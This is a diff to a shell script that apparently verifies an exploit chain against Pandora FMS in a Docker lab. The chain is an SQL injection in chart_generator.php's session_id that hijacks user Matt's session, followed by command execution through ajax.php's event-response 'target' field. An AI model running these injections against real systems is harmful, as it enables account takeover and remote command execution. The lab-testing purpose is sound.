@@ -37,6 +37,18 @@ payload="' OR id_session=(SELECT id_session FROM tsessions_php WHERE data LIKE '
 curl -fsS --max-time 20 -c "$tmp/cookies" -b "$tmp/cookies" --get \
   -H 'Host: pandora.panda.ttp' --data-urlencode "session_id=$payload" \
   "$base/include/chart_generator.php" -o "$tmp/chart.html"
+php_session_id="$(awk '$6 == "PHPSESSID" { value=$7 } END { print value }' "$tmp/cookies")"
+case "$php_session_id" in
+  ''|*[!A-Za-z0-9_-]*) echo 'SQLi did not return a valid PHP session cookie' >&2; exit 1 ;;
+esac
+mysql_root_password="$(docker exec "$container" cat /etc/pandora/mysql-root-password)"
+session_data_hex="$(docker exec -e MYSQL_PWD="$mysql_root_password" "$container" \
+  mysql --protocol=socket -uroot -Nse \
+  "SELECT HEX(data) FROM pandora.tsessions_php WHERE id_session='$php_session_id'")"
+case "$session_data_hex" in
+  *69645f7573756172696f7c733a343a226d617474223b*) ;;
+  *) echo 'SQLi cookie does not resolve to a serialized Matt session' >&2; exit 1 ;;
+esac
 curl -fsS --max-time 20 -b "$tmp/cookies" -H 'Host: pandora.panda.ttp' \
   "$base/index.php?sec=estado&sec2=operation/agentes/estado_agente" -o "$tmp/matt.html"
 grep -qi 'logout' "$tmp/matt.html"
@@ -44,12 +56,15 @@ grep -qi 'matt' "$tmp/matt.html"
 
 perform_event() {
   local command="$1"
-  curl -sS --max-time 20 -b "$tmp/cookies" -c "$tmp/cookies" \
+  local status
+  status="$(curl -sS --max-time 20 -o "$tmp/event-response" -w '%{http_code}' \
+    -b "$tmp/cookies" -c "$tmp/cookies" \
     -H 'Host: pandora.panda.ttp' -H 'X-Requested-With: XMLHttpRequest' \
     --data-urlencode 'page=include/ajax/events' \
     --data-urlencode 'perform_event_response=10000000' \
     --data-urlencode "target=$command" --data-urlencode 'response_id=1' \
-    "$base/ajax.php" > "$tmp/event-response"
+    "$base/ajax.php")"
+  test "$status" = 200
   ! grep -q 'Error executing response' "$tmp/event-response"
 }
 
